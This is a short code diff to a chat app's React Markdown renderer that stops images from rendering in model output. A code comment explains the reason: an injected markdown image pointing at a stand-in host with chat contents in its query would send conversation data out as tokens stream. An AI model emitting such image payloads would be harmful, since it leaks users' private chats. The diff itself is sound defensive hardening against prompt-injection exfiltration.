@@ -1,5 +1,7 @@
 "use client";
 // Markdown for answers. react-markdown does not render raw HTML, so model output cannot inject markup.
+// Images are never rendered: an image URL is fetched without a click, so an injected ![](https://host/?q=<chat>) would
+// send data out while the tokens stream, before the output guard checks the final answer. The CSP (proxy.ts) blocks them too.
 import ReactMarkdown, { type Components } from "react-markdown";
 
 const components: Components = {
@@ -19,5 +21,9 @@ const components: Components = {
 };
 
 export function Markdown({ text }: { text: string }) {
-  return <ReactMarkdown components={components}>{text}</ReactMarkdown>;
+  return (
+    <ReactMarkdown components={components} disallowedElements={["img"]} unwrapDisallowed>
+      {text}
+    </ReactMarkdown>
+  );
 }
